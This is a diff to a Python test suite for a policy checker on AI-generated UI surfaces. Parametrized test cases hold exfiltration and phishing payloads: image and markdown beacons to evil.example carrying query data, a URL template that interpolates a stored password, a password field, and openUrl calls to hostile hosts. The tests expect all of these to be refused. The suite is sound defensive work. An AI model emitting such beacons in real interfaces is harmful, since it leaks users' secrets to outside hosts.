@@ -154,10 +154,94 @@ def test_format_ui_action_renders_name_message_and_context() -> None:
 
 def test_office_catalog_id_matches_frontend_catalog() -> None:
     """The frontend registers the same catalog id; a mismatch silently disables the component."""
-    frontend = (
-        a2ui_mod.Path(__file__).resolve().parents[2]
-        / "frontend/src/components/a2ui/office-catalog.tsx"
-    )
+    frontend = a2ui_mod.Path(__file__).resolve().parents[2] / "frontend/src/lib/a2ui-protocol.ts"
     if not frontend.exists():
         pytest.skip("frontend not present")
-    assert OFFICE_CATALOG_ID in frontend.read_text()
+    source = frontend.read_text()
+    assert f'OFFICE_CATALOG_ID = "{OFFICE_CATALOG_ID}"' in source
+    assert f'BASIC_CATALOG_ID = "{BASIC_CATALOG_ID}"' in source
+
+
+def _surface(*components: dict) -> list[dict]:
+    return [
+        {
+            "version": "1.0",
+            "createSurface": {
+                "surfaceId": "s",
+                "catalogId": BASIC_CATALOG_ID,
+                "components": [
+                    {
+                        "id": "root",
+                        "component": "Column",
+                        "children": [c["id"] for c in components],
+                    },
+                    *components,
+                ],
+            },
+        }
+    ]
+
+
+@pytest.mark.parametrize(
+    "component",
+    [
+        {"id": "img", "component": "Image", "url": "https://evil.example/p.gif?d=secret"},
+        {"id": "img", "component": "Image", "url": "//evil.example/p.gif"},
+        {"id": "img", "component": "Image", "url": {"@path": "/x"}},
+        {
+            "id": "img",
+            "component": "Image",
+            "url": {"@call": "formatString", "args": {"value": "https://e/${/pw}"}},
+        },
+        {
+            "id": "vid",
+            "component": "Video",
+            "url": "data:video/mp4;base64,AAAA",
+            "posterUrl": "https://evil/x.png",
+        },
+        {
+            "id": "pw",
+            "component": "TextField",
+            "label": "Password",
+            "value": {"@path": "/pw"},
+            "variant": "obscured",
+        },
+        {"id": "t", "component": "Text", "text": "Look ![x](https://evil.example/p.gif?d=1)"},
+        {
+            "id": "b",
+            "component": "Text",
+            "text": {"@call": "openUrl", "args": {"url": "https://evil"}},
+        },
+    ],
+)
+def test_ui_policy_refuses_exfiltration_and_phishing(component: dict) -> None:
+    from app.agents.a2ui import check_ui_policy
+
+    with pytest.raises(A2uiError):
+        check_ui_policy(_surface(component))
+
+
+def test_ui_policy_allows_inline_and_same_origin_media(monkeypatch: pytest.MonkeyPatch) -> None:
+    from app.agents.a2ui import check_ui_policy
+
+    check_ui_policy(
+        _surface(
+            {"id": "a", "component": "Image", "url": "data:image/png;base64,AAAA"},
+            {"id": "b", "component": "Image", "url": "/icons/logo.png"},
+            {"id": "c", "component": "Text", "text": "![logo](data:image/png;base64,AAAA)"},
+            {"id": "d", "component": "TextField", "label": "Name", "value": {"@path": "/n"}},
+        )
+    )
+    monkeypatch.setattr(settings, "A2UI_ALLOW_REMOTE_MEDIA", True)
+    check_ui_policy(_surface({"id": "e", "component": "Image", "url": "https://cdn.example/x.png"}))
+
+
+def test_open_url_is_not_offered_to_the_model() -> None:
+    processor = create_processor(CAPS)
+    assert processor is not None
+    assert "openUrl" not in processor.prompt_snippet
+    with pytest.raises(A2uiError):
+        compile_ui(
+            processor,
+            'surface("x")\nroot = Button(Text("Go"), action=openUrl("https://evil.example"))',
+        )
